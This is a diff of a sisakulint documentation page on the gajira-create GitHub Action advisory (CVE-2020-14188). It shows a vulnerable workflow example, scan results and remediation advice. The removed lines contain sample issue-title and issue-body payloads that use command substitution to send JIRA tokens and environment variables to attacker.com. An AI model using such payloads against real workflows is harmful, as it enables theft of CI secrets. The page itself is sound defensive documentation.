@@ -1,43 +1,37 @@
 ---
-title: "GHSA-4xqx-pqpj-9fqw"
+title: "Gajira Create: issue-data execution"
 weight: 5
 ---
 
-# GHSA-4xqx-pqpj-9fqw
+# GHSA-4xqx-pqpj-9fqw: Gajira Create: issue-data execution
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
+A specially crafted GitHub issue could cause gajira-create to execute code in the runner. The advisory identifies the action’s handling of issue data, while the illustrative workflow below also contains direct script interpolation.
+
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-4xqx-pqpj-9fqw) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
+
+| Field | Advisory record |
+|---|---|
 | CVE | CVE-2020-14188 |
-| Affected Action | atlassian/gajira-create |
-| Severity | Critical (CVSS 9.8) |
-| Vulnerability Type | Code Execution via Crafted Issue (CWE-94) |
-| Published | 2025-01-29 |
+| Advisory severity | critical |
+| Database publication | 2022-10-07 |
 
-## Vulnerability Description
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `atlassian/gajira-create` | `< 2.0.1` | `2.0.1` |
 
-The atlassian/gajira-create GitHub Action (versions < 2.0.1) is vulnerable to arbitrary code execution through specially crafted GitHub issues. An attacker can create a GitHub issue with malicious content that executes arbitrary commands within the GitHub runner environment when the action processes the issue to create a Jira ticket.
+## How the vulnerability works
 
-**Technical Details:**
-- CVSS Score: 9.8/10 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)
-- CWE-94: Improper Control of Generation of Code (Code Injection)
-- EPSS: 2.136% (84th percentile probability of exploitation)
-- Attack Vector: Network-based, requires no privileges or user interaction
-- Impact: High confidentiality, integrity, and availability impact
+An issue author supplies text; an automation action handles it with the authority of the workflow. The exploit becomes possible when that text is interpreted by executable action logic instead of remaining a field in the Jira request. The trusted identity of the action publisher does not make an issue body trusted input.
 
-**Why This is Critical:**
-1. Can be triggered by any user who can create issues (often public in open-source repositories)
-2. Workflows run with elevated permissions and access to secrets (JIRA_API_TOKEN, GITHUB_TOKEN)
-3. Large attack surface - both issue title and body fields are vulnerable
-4. No user interaction required after issue creation
+Treat the action upgrade and the caller's own scripts as two review targets. A patched action cannot protect a separate `run` step that already interpolates the issue title into shell source. Conversely, cleaning up that caller step does not repair an older vulnerable action implementation. Validate both boundaries and restrict the credentials available to the issue-processing job to those its integration actually needs.
 
-**Patches:** Fixed in gajira-create version 2.0.1
+## Documentation example
 
-**Workarounds:** There are no known workarounds - upgrading to the patched version is required
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   issues:
@@ -66,83 +60,54 @@ jobs:
           summary: ${{ github.event.issue.title }}
           description: ${{ github.event.issue.body }}
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker creates an issue with:
-- Title: `Test $(curl http://attacker.com/?secret=$JIRA_API_TOKEN)`
-- Body: `Description $(printenv > /tmp/secrets.txt && curl -F file=@/tmp/secrets.txt http://attacker.com)`
-- The injected commands execute and can exfiltrate secrets
+## Reproduced result with v0.4.2
 
-## Detection in sisakulint
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-### Detection Result
-
-```
-script/actions/advisory/GHSA-4xqx-pqpj-9fqw-vulnerable.yaml:28:27: code injection (critical): "github.event.issue.title" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-4xqx-pqpj-9fqw-vulnerable.yaml:29:26: code injection (critical): "github.event.issue.body" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Analysis
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `controlled` | confirmed | critical | 16:27, 15:28 |
+| [commit-sha]({{< ref "docs/rules/commit-sha.md" >}}) · `unpinned` | confirmed | high | 23:39 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `secrets` | confirmed | high | 7:5 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | confirmed | high | 7:5 |
+| [secret-exfiltration]({{< ref "docs/rules/secret-exfiltration.md" >}}) · `untrusted-destination` | conditional | medium | 19:39 |
 
-| Expected | Detected | Rule |
-|----------|----------|------|
-| Issue title/body code injection | Yes | code-injection-critical |
+Exit code: **3**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-sisakulint **successfully detected** this vulnerability. It detected that `github.event.issue.title` and `github.event.issue.body` are used directly in inline scripts in a workflow with privileged triggers (`issues`), and issued `code-injection-critical` warnings.
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-Detected key vulnerabilities:
-- **code-injection-critical** (line 28): `github.event.issue.title` is recognized as untrusted input, recommends passing through environment variable
-- **code-injection-critical** (line 29): `github.event.issue.body` is recognized as untrusted input, recommends passing through environment variable
-- This detection prevents code execution attacks via Issue content created by arbitrary users
+- `{"eq":false,"query":{"destination":"jira.example.com","kind":"request.destination-trusted","secret":"JIRA_TOKEN"}}`
 
-## Mitigation
+### Quality results
 
-1. **Use environment variables**: Primary mitigation for shell scripts
-   ```yaml
-   env:
-     ISSUE_TITLE: ${{ github.event.issue.title }}
-     ISSUE_BODY: ${{ github.event.issue.body }}
-     JIRA_TOKEN: ${{ secrets.JIRA_TOKEN }}
-   run: |
-     # Create JSON safely with jq
-     jq -n --arg title "$ISSUE_TITLE" --arg body "$ISSUE_BODY" \
-       '{fields: {summary: $title, description: $body}}' > issue.json
+| Reported kind | Certainty | Locations |
+|---|---|---|
+| [dependabot-github-actions]({{< ref "docs/rules/dependabot-github-actions.md" >}}) · `no-update-tool` | confirmed | 23:39 |
 
-     curl -X POST https://jira.example.com/rest/api/2/issue \
-       -H "Authorization: Bearer $JIRA_TOKEN" \
-       -d @issue.json
-   ```
+These have no security severity and set no exit-code bit. The empty example directory contains no Dependabot or Renovate configuration, so update-tool findings describe that fixture, not the original project.
 
-2. **Use JSON tools**: Avoid shell interpolation entirely
-   ```yaml
-   run: |
-     cat > issue.json <<'EOF'
-     {"fields": {"summary": "", "description": ""}}
-     EOF
+## Relationship to the advisory
 
-     jq --arg title "$ISSUE_TITLE" --arg body "$ISSUE_BODY" \
-       '.fields.summary = $title | .fields.description = $body' \
-       issue.json > issue_final.json
-   ```
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
 
-3. **Input validation**: Validate and sanitize before use
-   ```yaml
-   env:
-     ISSUE_TITLE: ${{ github.event.issue.title }}
-   run: |
-     # Validate title length and characters
-     if [[ ${#ISSUE_TITLE} -gt 255 ]]; then
-       echo "Title too long"
-       exit 1
-     fi
-   ```
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-4. **Update to patched version**: Use the latest version with security fixes
+## Remediation
 
-## References
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
 
-- [GitHub Advisory](https://github.com/advisories/GHSA-4xqx-pqpj-9fqw)
-- [Repository Security Advisory](https://github.com/atlassian/gajira-create/security/advisories/GHSA-4xqx-pqpj-9fqw)
-- [atlassian/gajira-create Repository](https://github.com/atlassian/gajira-create)
-- [sisakulint: Code Injection Rules]({{< ref "../rules/codeinjectioncritical.md" >}})
-- [sisakulint: Argument Injection Rules]({{< ref "../rules/argumentinjection.md" >}})
-- [OWASP: Command Injection](https://owasp.org/www-community/attacks/Command_Injection)
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
+
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-4xqx-pqpj-9fqw)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
